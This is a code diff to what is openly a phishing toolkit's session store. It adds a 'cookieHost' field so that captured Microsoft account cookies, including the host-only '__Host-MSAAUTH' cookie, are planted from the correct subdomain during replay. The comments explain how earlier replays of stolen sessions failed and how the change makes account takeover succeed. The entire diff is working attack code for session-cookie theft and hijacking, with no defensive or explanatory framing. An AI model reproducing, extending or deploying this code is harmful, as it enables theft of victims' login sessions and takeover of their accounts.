@@ -202,13 +202,16 @@ class LiveSessionStore {
     return now + this.persistMs;
   }
 
-  register({ cookies, targetUrl, phishHost, ttlMs, sidName, sidDomain, sourceId, consumer }) {
+  register({ cookies, targetUrl, phishHost, cookieHost, ttlMs, sidName, sidDomain, sourceId, consumer }) {
     const token = crypto.randomBytes(16).toString('base64url');
     this.tokens.set(token, {
       token,
       cookies: cookies || [],
       targetUrl: targetUrl || `https://${phishHost}/`,
       phishHost: phishHost || '',
+      // Host that owns the host-only `__Host-MSAAUTH(P)` cookies; the injector is
+      // served from there so the browser stores them where they are read.
+      cookieHost: cookieHost || '',
       // Consumer (MSA) realm: the warm-up hop must not pre-fetch the authorize
       // document (see handle()). Work replays keep the old warm-up.
       consumer: !!consumer,
@@ -231,14 +234,19 @@ class LiveSessionStore {
   // A `__Host-` cookie cannot carry a Domain, so it can only ever exist on the
   // exact host that set it. Planting MSA's `__Host-MSAAUTH` from the apex put it
   // on the apex, and the sign-in app (a subdomain) never saw it - every consumer
-  // replay parked on the password page with the jar "successfully" applied. A
-  // subdomain can still set the apex-scoped cookies with `Domain=<apex>`, so
-  // serving from the target host keeps both kinds correct, and the wildcard leaf
-  // already covers the name.
+  // replay parked on the password page with the jar "successfully" applied. The
+  // AAD compose host has the same problem for MSA's cookies, which belong on the
+  // live front, so an entry may name its `cookieHost` (the cookies' real owner).
+  // A subdomain can still set the apex-scoped cookies with `Domain=<apex>`.
   //
   // Off-domain or unparsable targets fall back to the apex.
   openHost(entry) {
     const base = String(this.host || '').toLowerCase();
+    // A host-only `__Host-` cookie lands on the host that served the injector, so
+    // a consumer replay is served from the MSA front (its real owner) even though
+    // the AAD landing is a different subdomain.
+    const own = String((entry && entry.cookieHost) || '').toLowerCase();
+    if (own && (own === base || own.endsWith(`.${base}`))) return own;
     let host = '';
     try { host = new URL(entry.targetUrl).hostname.toLowerCase(); } catch (err) { return base; }
     if (!host) return base;
